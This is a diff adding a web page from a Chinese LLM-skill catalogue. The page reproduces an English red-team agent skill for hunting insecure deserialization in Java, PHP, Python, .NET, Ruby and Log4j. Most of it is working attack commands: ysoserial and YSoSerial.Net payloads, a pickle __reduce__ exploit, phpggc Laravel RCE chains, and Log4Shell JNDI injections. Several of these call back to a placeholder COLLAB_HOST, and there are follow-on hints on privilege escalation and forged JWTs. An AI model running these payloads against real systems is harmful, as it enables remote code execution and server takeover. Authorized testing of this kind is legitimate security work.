@@ -1,0 +1,140 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt Insecure Deserialization — Java gadget chains (ysoserial), PHP object injection (phpggc), Python pickle RCE, .NET BinaryFormatter, Ruby Marshal.load, JNDI/Log4Shell. RCE via deserialization is almost always Critical">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-DESERIALIZATION — Insecure Deserialization · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-DESERIALIZATION — Insecure Deserialization</h1>
+<p class="lede">Hunt Insecure Deserialization — Java gadget chains (ysoserial), PHP object injection (phpggc), Python pickle RCE, .NET BinaryFormatter, Ruby Marshal.load, JNDI/Log4Shell. RCE via deserialization is almost always Critical</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-deserialization-56806956cb/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-deserialization-56806956cb-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-deserialization/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-deserialization/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Target runs Java, PHP serialization, Python pickle, .NET.</li><li>Ruby on Rails.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>interactsh-client</code>, <code>phpggc</code>, <code>python3</code>, <code>ysoserial</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Java serialized objects start with AC ED 00 05 (hex) or rO0A (base64)
+echo &quot;rO0ABXQ=&quot; | base64 -d | xxd | head -1  # shows: ac ed 00 05
+
+# PHP serialization: O:8:&quot;stdClass&quot;:0:{}
+# Python pickle: starts with \x80\x04 (protocol 4) or \x80\x02
+
+# Apache Shiro: rememberMe cookie present
+curl --max-time 30 --connect-timeout 10 -sI https://$TARGET/ | grep -i &quot;Set-Cookie.*rememberMe&quot;
+
+# Log4j: test user-controlled fields for JNDI interpolation
+curl --max-time 30 --connect-timeout 10 -H &#x27;User-Agent: ${jndi:dns://COLLAB_HOST/a}&#x27; https://$TARGET/</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>Deserialization bugs are almost always Critical — they lead directly to RCE without prerequisite conditions.</p><p><strong>Highest-value chains:</strong></p><ul><li><strong>Java ysoserial gadget chains</strong> — CommonsCollections, Spring, JNDI, Groovy gadgets → full OS command execution</li><li><strong>PHP Object Injection</strong> — <code>__wakeup</code> / <code>__destruct</code> magic methods → file write / RCE</li><li><strong>Python pickle</strong> — <code>pickle.loads(attacker_data)</code> → <code>__reduce__</code> → <code>os.system(&#x27;id&#x27;)</code></li><li><strong>.NET BinaryFormatter</strong> — TypeConfuseDelegate gadget chain → RCE</li><li><strong>Ruby Marshal.load</strong> — Gem::Requirement, Gem::Installer gadgets → RCE</li><li><strong>JNDI injection</strong> — Log4Shell pattern: <code>${jndi:ldap://attacker/a}</code> → class load → RCE</li></ul><hr><h4>Attack Surface Signals</h4><h5>Detection Patterns</h5><pre><code class="language-bash"># Java serialized objects start with AC ED 00 05 (hex) or rO0A (base64)
+echo &quot;rO0ABXQ=&quot; | base64 -d | xxd | head -1  # shows: ac ed 00 05
+
+# PHP serialization: O:8:&quot;stdClass&quot;:0:{}
+# Python pickle: starts with \x80\x04 (protocol 4) or \x80\x02
+
+# Apache Shiro: rememberMe cookie present
+curl --max-time 30 --connect-timeout 10 -sI https://$TARGET/ | grep -i &quot;Set-Cookie.*rememberMe&quot;
+
+# Log4j: test user-controlled fields for JNDI interpolation
+curl --max-time 30 --connect-timeout 10 -H &#x27;User-Agent: ${jndi:dns://COLLAB_HOST/a}&#x27; https://$TARGET/</code></pre><h5>Header / Cookie Signals</h5><pre><code>Content-Type: application/x-java-serialized-object
+Cookie containing rO0= prefix (Java base64 serialized)
+Cookie: rememberMe= (Apache Shiro)
+Cookie: _VIEWSTATE (ASP.NET ViewState without encryption)
+Endpoints: /remoting/, /invoker/, /jmx-console/, /wls-wsat/</code></pre><hr><h4>Step-by-Step Hunting Methodology</h4><h5>Phase 1 — Java Deserialization (ysoserial)</h5><pre><code class="language-bash"># Install ysoserial
+wget https://github.com/frohoff/ysoserial/releases/latest/download/ysoserial-all.jar
+
+# Generate OOB detection payload
+java -jar ysoserial-all.jar CommonsCollections6 \
+  &#x27;curl http://COLLAB_HOST/ysoserial&#x27; | base64 -w0
+
+# Send as body or cookie
+java -jar ysoserial-all.jar CommonsCollections6 &#x27;id &gt; /tmp/pwned&#x27; | base64 | \
+  curl --max-time 30 --connect-timeout 10 -s https://$TARGET/wls-wsat/CoordinatorPortType \
+    -H &quot;Content-Type: application/x-java-serialized-object&quot; \
+    --data-binary @-
+
+# Apache Shiro exploit (default AES key)
+python3 shiro_exploit.py -u https://$TARGET/ -c &quot;id&quot;</code></pre><h5>Phase 2 — PHP Object Injection</h5><pre><code class="language-bash"># Find unserialize() calls in source
+grep -r &quot;unserialize(&quot; --include=&quot;*.php&quot; .
+
+# Inject test: O:8:&quot;stdClass&quot;:1:{s:4:&quot;test&quot;;s:5:&quot;value&quot;;}
+# Send in cookie, POST param, or hidden form field
+# If error changes → deserialization confirmed
+
+# Craft gadget chain using phpggc
+git clone https://github.com/ambionics/phpggc
+php phpggc -l  # list chains
+php phpggc Laravel/RCE5 system id | base64</code></pre><h5>Phase 3 — Python Pickle</h5><pre><code class="language-bash"># Generate OOB payload
+python3 -c &quot;
+import pickle, os, base64
+class Exploit(object):
+    def __reduce__(self):
+        return (os.system, (&#x27;curl http://COLLAB_HOST/pickle-rce&#x27;,))
+print(base64.b64encode(pickle.dumps(Exploit())).decode())
+&quot;
+
+# Send as cookie or POST body
+curl --max-time 30 --connect-timeout 10 -s https://$TARGET/api/load-model \
+  -H &quot;Content-Type: application/octet-stream&quot; \
+  --data-binary @payload.pkl</code></pre><h5>Phase 4 — .NET ViewState</h5><pre><code class="language-bash"># Check if ViewState is unsigned (MAC disabled)
+# Look for __VIEWSTATE in HTML source without __VIEWSTATEMAC
+
+# YSoSerial.Net
+dotnet YSoSerial.exe -f BinaryFormatter -g TypeConfuseDelegate \
+  -c &quot;cmd /c curl http://COLLAB_HOST/viewstate-rce&quot; -o base64</code></pre><h5>Phase 5 — Log4Shell / JNDI</h5><pre><code class="language-bash"># Test all user-controlled inputs
+COLLAB=&quot;COLLAB_HOST&quot;
+for HEADER in &quot;User-Agent&quot; &quot;X-Forwarded-For&quot; &quot;Referer&quot; &quot;X-Api-Version&quot; &quot;Accept-Language&quot;; do
+  curl --max-time 30 --connect-timeout 10 -s https://$TARGET/ -H &quot;$HEADER: \${jndi:dns://$COLLAB/$HEADER}&quot; &amp;
+done
+
+# Test POST body fields
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &quot;{\&quot;username\&quot;: \&quot;\${jndi:ldap://$COLLAB/a}\&quot;}&quot;</code></pre><h5>Phase 6 — Ruby Marshal</h5><pre><code class="language-bash"># Look for Marshal.load in source
+grep -r &quot;Marshal.load\|Marshal.restore&quot; --include=&quot;*.rb&quot; .
+
+# Gem::Requirement gadget chain via marshalable objects
+# Use ruby-advisory-db gadgets</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Deserialization signal</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">Any deser RCE</td><td style="text-align:left">/etc/passwd + id output</td><td style="text-align:left">Prove arbitrary command execution</td></tr><tr><td style="text-align:left">RCE as low-privilege user</td><td style="text-align:left">Find SUID binaries / sudo rules</td><td style="text-align:left">Privilege escalation → root</td></tr><tr><td style="text-align:left">Blind RCE (OOB callback)</td><td style="text-align:left">DNS callback → confirm exec</td><td style="text-align:left">Sufficient for Critical PoC</td></tr><tr><td style="text-align:left">Log4Shell</td><td style="text-align:left">LDAP → JNDI → class load</td><td style="text-align:left">Full RCE on JVM process</td></tr></tbody></table></div><hr><h4>Automation</h4><pre><code class="language-bash"># OOB listener
+interactsh-client -v -n 5
+
+# JNDI exploit kit
+git clone https://github.com/pimps/JNDI-Exploit-Kit</code></pre><hr><h4>Validation</h4><p>✅ DNS/HTTP callback from COLLAB host: blind deserialization confirmed ✅ Command output in response: full RCE confirmed</p><p><strong>Severity:</strong> Almost always <strong>Critical</strong> — RCE with server process privileges.</p><h4>Pitfalls</h4><ul><li><strong>ysoserial payload without gadget chain</strong> — generating a payload is not exploitation. Need to confirm the target&#x27;s classpath contains the specific gadget.</li><li><strong>Java deserialization vs PHP unserialize</strong> — different languages, different tools. Don&#x27;t cross-apply payloads.</li><li><strong>Base64-encoded payload but server expects raw binary</strong> — some servers accept base64, others raw. Test both encodings.</li><li><strong>Content-Type mismatch</strong> — Java deserialization typically expects <code>application/x-java-serialized-object</code> or <code>application/octet-stream</code>. Wrong Content-Type may cause silent rejection.</li><li><strong>WAF deserialization filtering</strong> — many WAFs block known ysoserial gadget signatures. The bug may still exist but require a custom gadget chain.</li></ul><hr><h4>Verification</h4><ol><li><strong>ysoserial availability</strong> — check if ysoserial is installed:<br>```bash<br>which ysoserial 2&gt;/dev/null || ls /opt/ysoserial*.jar 2&gt;/dev/null | head -1 &amp;&amp; echo &quot;PASS: ysoserial found&quot; || echo &quot;NOTE: ysoserial not installed&quot;<br>```</li><li><strong>PHP deserialization test</strong> — verify PHP payload generation:<br>```bash<br>php -r &quot;echo serialize([&#x27;test&#x27;=&gt;&#x27;value&#x27;]);&quot; 2&gt;/dev/null &amp;&amp; echo &quot;PASS: PHP serialize works&quot; || echo &quot;NOTE: PHP not available&quot;<br>```</li></ol><p>All tests verify deserialization probing.</p><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-rce</code></strong> — Deserialization is the canonical server-side RCE path. Chain primitive: Java ysoserial gadget chain (CommonsCollections6) → OS command execution as the application server user → <code>id</code> / <code>whoami</code> in response or OOB callback.</li><li><strong><code>hunt-aspnet</code></strong> — ASP.NET ViewState deserialization is a .NET-specific RCE class. Chain primitive: <code>__VIEWSTATEENCRYPTED=&quot;&quot;</code> (signed-only) + leaked <code>&lt;machineKey&gt;</code> validationKey → <code>ysoserial.net -p ViewState -g TypeConfuseDelegate</code> → RCE as IIS worker process.</li><li><strong><code>hunt-lfi</code></strong> — PHP <code>phar://</code> deserialization chains file upload with PHP object injection. Chain primitive: upload a polyglot JPEG + PHAR file → include it via <code>phar:///path/to/upload.jpg</code> → <code>__wakeup</code>/<code>__destruct</code> magic methods called → RCE via PHP gadget chain.</li><li><strong><code>hunt-xxe</code></strong> — XML external entity processing often pairs with XML deserialization sinks. Chain primitive: SOAP endpoint accepts XML → XXE exfiltrates <code>/etc/passwd</code> via OOB DTD → combined with Java deserialization if the XML parser uses XStream or similar.</li><li><strong><code>hunt-api-misconfig</code></strong> — JWT <code>alg:none</code> or weak HMAC secret is a deserialization-equivalent — the server deserializes the token payload without verifying integrity. Chain primitive: <code>{&quot;alg&quot;:&quot;none&quot;,&quot;typ&quot;:&quot;JWT&quot;}.{&quot;sub&quot;:&quot;admin&quot;,&quot;role&quot;:&quot;admin&quot;}.</code> → server accepts forged JWT payload as deserialized identity.</li><li><strong><code>security-arsenal</code></strong> — Reach for the Deserialization Payload Tree: ysoserial Java gadget chains (CommonsCollections, Spring, JNDI, Groovy, ROME), ysoserial.net (.NET BinaryFormatter, ViewState, ObjectStateFormatter), PHPGGC (Laravel, CodeIgniter, Zend), Python pickle <code>__reduce__</code>, Ruby Marshal <code>Gem::Installer</code>, and the JNDI/Log4Shell chain.</li><li><strong><code>triage-validation</code></strong> — Apply the Pre-Severity Gate before claiming Critical. A Java serialized object header (<code>AC ED 00 05</code> / <code>rO0ABX</code>) in a cookie does NOT confirm the application deserializes it — confirm by sending a crafted ysoserial payload with an OOB callback. Deserialization found = Critical, but deserialization <em>confirmed</em> = the higher value.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-deserialization">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-deserialization</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 e08ffecfa10dc9d4e5c44f35c883860031ce048d27b00b445fbe3c74870a610f</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
